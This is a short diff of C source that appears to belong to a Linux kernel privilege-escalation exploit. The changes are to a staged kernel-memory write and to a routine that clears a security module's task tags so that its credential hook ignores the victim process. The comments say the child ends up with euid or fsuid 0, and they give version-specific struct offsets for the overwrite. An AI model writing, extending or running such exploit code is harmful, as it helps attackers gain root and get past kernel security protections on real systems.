@@ -3830,7 +3830,10 @@ static int stage_write(unsigned long long target, int mode,
  * The module's cred hook evaluates only an untagged task, so the victim must
  * be untagged before any credential write: without this the plant lands and
  * the child dies at its next syscall return with euid or fsuid 0 (measured
- * E1, qemu-timer/excerpts). Both endgames clear here, through the plant. */
+ * E1, qemu-timer/excerpts). Both endgames clear here, through the plant.
+ * The shared policy writes ONLY the flags word (tag A + the syscall-tracepoint
+ * bit); tag B is deliberately left untouched because its aligned window is
+ * thread_info.cpu on 6.x and thread_info.scs_sp on 5.10. */
 static int vrko_stage_write_zero(void *ctx, unsigned long long addr, const char *what)
 {
     return stage_write(addr, 0, what, (unsigned char *)ctx, NULL) == 0 ? 0 : -1;
@@ -3863,8 +3866,7 @@ static int vrko_clear_child(unsigned char *raw, const char *release)
         logf("[+] vr.ko tags cleared (task=%#llx)\n", g_child_task);
         return 0;
     }
-    logf("[-] vr.ko tag clear failed (phase=%s)\n",
-         st == VRKO_CLEAR_FLAGS_FAILED ? "flags" : "tagB");
+    logf("[-] vr.ko tag clear failed\n");
     return -1;
 }
 
